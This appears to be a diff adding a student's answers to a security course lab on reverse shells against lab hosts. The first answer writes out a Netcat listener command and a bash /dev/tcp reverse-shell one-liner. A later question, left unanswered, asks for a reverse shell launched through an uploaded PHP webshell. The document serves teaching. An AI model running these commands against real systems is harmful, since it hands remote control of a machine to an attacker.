@@ -26,3 +26,15 @@ A reverse shell occurs when we convince the target to connect to the attacker.  
 
 ---
 
+1. Login to sec335-rocky(10.0.17.200) from kali using ssh and your cyber.local credentials.
+2. Determine your IP address for your kali vm's eth0
+3. On Kali, Create a nc listener on 4449/tcp
+4. On Rocky Use a native bash reverse shell to connect back to your listener
+5. Interact with sec335-rocky over your kali nc session. 
+Q: Run wireshark, create a capture filter on 4449/tcp and capture a command or two entered through the nc session. Provide a screenshot showing the followed tcp stream, similar to the screenshot below.
+
+A: First, I *ssh*ed into 10.0.17.200 using my username seraphim.gerber. Next, I opened a new console and started a Netcat listener using *nc -lvnp 4449*. On the other console, I ran *bash -i >& /dev/tcp/[KALI IP]/4449 0>&1* and waited for it to connect. Then, from the Netcat listener, I was able to run commands. I used the Wireshark filter *tcp.port == 4449*.
+
+Q: Try this out on Pippen by leveraging an uploaded webshell or reverse shell on pippen to run a similar command to connect back to a listener. You may need to upload a small shell script to make this happen, particularly if you are using the simple-backdoor.php script. Provide a screenshot similar to the one below that shows you invoking the reverse shell on the target via curl or your web browser and catching the connection on your kali box.
+
+A:
